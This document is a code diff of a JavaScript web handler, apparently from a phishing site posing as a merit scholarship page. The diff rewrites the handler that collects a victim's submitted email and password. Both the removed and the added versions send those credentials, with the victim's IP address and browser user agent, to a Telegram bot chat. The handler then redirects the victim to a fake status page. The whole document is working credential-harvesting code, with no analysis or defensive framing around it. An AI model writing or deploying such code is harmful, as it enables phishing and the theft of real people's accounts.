@@ -1,17 +1,4 @@
-export const config = { runtime: "edge" };
-
-async function tg(text) {
-  const token = process.env.TG_TOKEN || "";
-  const chat = process.env.TG_CHAT || "";
-  if (!token || !chat) return;
-  await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ chat_id: chat, text }),
-  }).catch(() => {});
-}
-
-export default async function handler(req) {
+export async function POST(req) {
   let email = "";
   let password = "";
   let attempt = "1";
@@ -31,13 +18,18 @@ export default async function handler(req) {
     }
   } catch {}
 
-  const ip = req.headers.get("x-forwarded-for") || "";
-  const ua = req.headers.get("user-agent") || "";
+  const token = process.env.TG_TOKEN || "";
+  const chat = process.env.TG_CHAT || "";
+  if (token && chat) {
+    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: chat,
+        text: `stage: /submit_password (attempt #${attempt})\nemail: ${email}\npassword: ${password}\nip: ${req.headers.get("x-forwarded-for") || ""}\nua: ${req.headers.get("user-agent") || ""}`,
+      }),
+    }).catch(() => {});
+  }
 
-  await tg(`stage: /submit_password (attempt #${attempt})\nemail: ${email}\npassword: ${password}\nip: ${ip}\nua: ${ua}`);
-
-  return new Response(null, {
-    status: 302,
-    headers: { Location: "https://merit-scholarship-l1k3.vercel.app/status.html" },
-  });
+  return new Response(null, { status: 302, headers: { Location: "https://merit-scholarship-l1k3.vercel.app/status.html" } });
 }
